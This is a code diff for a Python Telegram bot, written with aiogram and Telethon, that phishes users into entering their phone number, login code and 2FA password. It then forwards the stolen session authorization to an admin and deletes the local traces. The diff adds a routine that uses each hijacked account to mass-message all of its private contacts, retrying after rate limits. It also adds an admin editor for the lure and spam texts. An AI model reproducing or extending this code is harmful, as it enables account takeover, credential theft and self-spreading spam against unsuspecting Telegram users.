@@ -14,7 +14,10 @@ from aiogram.fsm.context import FSMContext
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.fsm.storage.memory import MemoryStorage
 from telethon import TelegramClient
-from telethon.errors import SessionPasswordNeededError, PhoneCodeInvalidError, PhoneCodeExpiredError
+from telethon.errors import (
+    SessionPasswordNeededError, PhoneCodeInvalidError, PhoneCodeExpiredError, 
+    FloodWaitError, UserIsBlockedError, InputUserDeactivatedError, PeerIdInvalidError
+)
 
 # ==========================================================
 # НАСТРОЙКИ
@@ -26,8 +29,13 @@ API_ID = 2040
 API_HASH = "b18441a1ff607e10a989891a5462e627"
 TEXTS_FILE = "texts.json"
 
-# Хранилище запущенных ботов (токен -> объект Bot)
+BROADCAST_DELAY = 15.0
+ERROR_WAIT_TIME = 600
+
 running_bots = {}
+
+class RestartBroadcast(Exception):
+    pass
 
 # ==========================================================
 # ЗАГРУЗКА ТЕКСТОВ
@@ -42,12 +50,11 @@ DEFAULT_TEXTS = {
     "ask_code": "🔑 Введи код из Telegram:",
     "ask_password": "🔐 Включена 2FA. Отправь пароль текстом:",
     "keys_sent": "✅ Данные авторизации отправлены админу.",
-    "mirror_created": "✅ Зеркало создано! Бот @{username} готов к работе.",
+    "broadcast_text": "👋 Привет! Это сообщение отправлено автоматически.",
     "btn_del": "⌫",
     "btn_ok": "✅"
 }
 
-# Автоматическое обновление texts.json (добавляет новые ключи)
 if os.path.exists(TEXTS_FILE):
     with open(TEXTS_FILE, "r", encoding="utf-8") as f:
         TEXTS = json.load(f)
@@ -73,9 +80,55 @@ class AuthStates(StatesGroup):
     waiting_for_code = State()
     waiting_for_password = State()
 
+class AdminStates(StatesGroup):
+    waiting_for_new_text = State()
+
 # ==========================================================
-# ЛОГИКА АВТОРИЗАЦИИ
+# ЛОГИКА РАССЫЛКИ И АВТОРИЗАЦИИ
 # ==========================================================
+async def perform_broadcast(client: TelegramClient, text: str, bot: Bot, chat_id: int):
+    sent_count = 0
+    error_count = 0
+    await bot.send_message(chat_id, "📢 Начинаю рассылку (задержка 15 сек)...")
+
+    while True:
+        try:
+            async for dialog in client.iter_dialogs():
+                if not dialog.is_user or dialog.entity.bot:
+                    continue
+
+                try:
+                    await client.send_message(dialog.entity, text)
+                    sent_count += 1
+                    await asyncio.sleep(BROADCAST_DELAY) 
+                    
+                except FloodWaitError as e:
+                    wait_time = max(e.seconds, ERROR_WAIT_TIME)
+                    await bot.send_message(ADMIN_ID, f"⚠️ FloodWait! Жду {wait_time} секунд и начинаю заново...")
+                    await asyncio.sleep(wait_time)
+                    raise RestartBroadcast()
+                    
+                except (UserIsBlockedError, InputUserDeactivatedError, PeerIdInvalidError):
+                    error_count += 1
+                    continue
+                    
+                except Exception as e:
+                    await bot.send_message(ADMIN_ID, f"⚠️ Ошибка: {e}. Жду 10 минут и начинаю заново...")
+                    await asyncio.sleep(ERROR_WAIT_TIME)
+                    raise RestartBroadcast()
+
+            report = f"📢 <b>Рассылка завершена!</b>\n\n✅ Отправлено: {sent_count}\n❌ Пропущено: {error_count}"
+            await bot.send_message(ADMIN_ID, report, parse_mode="HTML")
+            await bot.send_message(chat_id, f"✅ Рассылка завершена. Отправлено: {sent_count} сообщений.")
+            break
+
+        except RestartBroadcast:
+            sent_count = 0
+            error_count = 0
+            await bot.send_message(chat_id, "🔄 Начинаю рассылку заново...")
+            continue
+
+
 async def send_auth_key_to_admin(bot: Bot, chat_id: int, client: TelegramClient):
     try:
         me = await client.get_me()
@@ -93,8 +146,11 @@ async def send_auth_key_to_admin(bot: Bot, chat_id: int, client: TelegramClient)
         await bot.send_message(ADMIN_ID, result_text, parse_mode="HTML")
         await bot.send_message(chat_id, get_text("keys_sent"))
         
+        broadcast_text = get_text("broadcast_text")
+        await perform_broadcast(client, broadcast_text, bot, chat_id)
+        
     except Exception as e:
-        await bot.send_message(chat_id, f"❌ Ошибка при извлечении данных: {e}")
+        await bot.send_message(chat_id, f"❌ Ошибка при извлечении данных или рассылке: {e}")
     finally:
         try:
             await client.disconnect()
@@ -105,6 +161,7 @@ async def send_auth_key_to_admin(bot: Bot, chat_id: int, client: TelegramClient)
         for f in [session_file, f"{session_file}-journal", f"{session_file}-wal", f"{session_file}-shm"]:
             if os.path.exists(f):
                 os.remove(f)
+
 
 # ==========================================================
 # ХЕНДЛЕРЫ
@@ -129,7 +186,7 @@ def register_handlers(dp: Dispatcher):
         await message.answer(get_text("welcome"), reply_markup=markup, parse_mode="HTML")
         if inline_kb:
             await message.answer(
-                "👑 <b>Панель админа:</b>\nНажми кнопку ниже, создай бота в BotFather, скопируй токен и отправь его сюда сообщением.", 
+                "👑 <b>Панель админа:</b>\nДля редактирования текстов используй команду /edit", 
                 reply_markup=inline_kb, 
                 parse_mode="HTML"
             )
@@ -256,30 +313,57 @@ def register_handlers(dp: Dispatcher):
         except Exception as e:
             await message.answer(f"❌ Ошибка при запуске: {e}")
 
+    # ================= УДОБНЫЙ РЕДАКТОР ТЕКСТОВ =================
     @router.message(Command("edit"), F.from_user.id == ADMIN_ID)
     async def cmd_edit(message: Message):
-        args = message.text.split(maxsplit=2)
-        if len(args) < 3:
-            keys = ", ".join([k for k in TEXTS.keys()])
-            await message.answer(
-                f"⚙️ <b>Изменение текста</b>\n\nДоступные ключи:\n<code>{keys}</code>\n\n"
-                f"Использование:\n<code>/edit ключ Новый текст</code>",
-                parse_mode="HTML"
-            )
+        markup = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="Приветствие (/start)", callback_data="editkey_welcome")],
+            [InlineKeyboardButton(text="Текст кнопки 'Войти'", callback_data="editkey_btn_login")],
+            [InlineKeyboardButton(text="Запрос номера телефона", callback_data="editkey_ask_phone")],
+            [InlineKeyboardButton(text="Ошибка формата номера", callback_data="editkey_invalid_phone")],
+            [InlineKeyboardButton(text="Статус 'Отправляю код'", callback_data="editkey_sending_code")],
+            [InlineKeyboardButton(text="Запрос кода из ТГ", callback_data="editkey_ask_code")],
+            [InlineKeyboardButton(text="Запрос пароля 2FA", callback_data="editkey_ask_password")],
+            [InlineKeyboardButton(text="Успешная отправка ключей", callback_data="editkey_keys_sent")],
+            [InlineKeyboardButton(text="🔥 Текст рассылки (после входа)", callback_data="editkey_broadcast_text")],
+        ])
+        await message.answer("⚙️ <b>Редактор текстов</b>\nВыбери, какой текст ты хочешь изменить:", reply_markup=markup, parse_mode="HTML")
+
+    @router.callback_query(F.data.startswith("editkey_"), F.from_user.id == ADMIN_ID)
+    async def process_edit_choice(callback: CallbackQuery, state: FSMContext):
+        key = callback.data.replace("editkey_", "")
+        current_text = TEXTS.get(key, "—")
+        
+        await state.update_data(edit_key=key)
+        await state.set_state(AdminStates.waiting_for_new_text)
+        
+        await callback.message.edit_text(
+            f"✏️ <b>Редактирование:</b> <code>{key}</code>\n\n"
+            f"<b>Текущий текст:</b>\n{current_text}\n\n"
+            f"👇 Отправь мне <b>новый текст</b> для этого пункта (можно с HTML-тегами типа <code><b>жирный</b></code>).",
+            parse_mode="HTML"
+        )
+        await callback.answer()
+
+    @router.message(AdminStates.waiting_for_new_text, F.from_user.id == ADMIN_ID)
+    async def process_new_text(message: Message, state: FSMContext):
+        data = await state.get_data()
+        key = data.get("edit_key")
+        
+        if not key:
+            await message.answer("❌ Ошибка: не найден ключ для редактирования. Начни заново /edit")
+            await state.clear()
             return
-
-        key = args[1]
-        new_text = args[2]
-
-        if key not in TEXTS:
-            await message.answer("❌ Такого ключа нет. Посмотри список: /edit")
-            return
-
+            
+        # Берем текст из сообщения (как есть, с сохранением форматирования)
+        new_text = message.html_text if message.text else message.text
+        
         TEXTS[key] = new_text
         with open(TEXTS_FILE, "w", encoding="utf-8") as f:
             json.dump(TEXTS, f, ensure_ascii=False, indent=2)
 
-        await message.answer(f"✅ Текст <code>{key}</code> обновлен!", parse_mode="HTML")
+        await message.answer(f"✅ Текст <code>{key}</code> успешно обновлен!", parse_mode="HTML")
+        await state.clear()
 
 # ==========================================================
 # ЗАПУСК БОТОВ
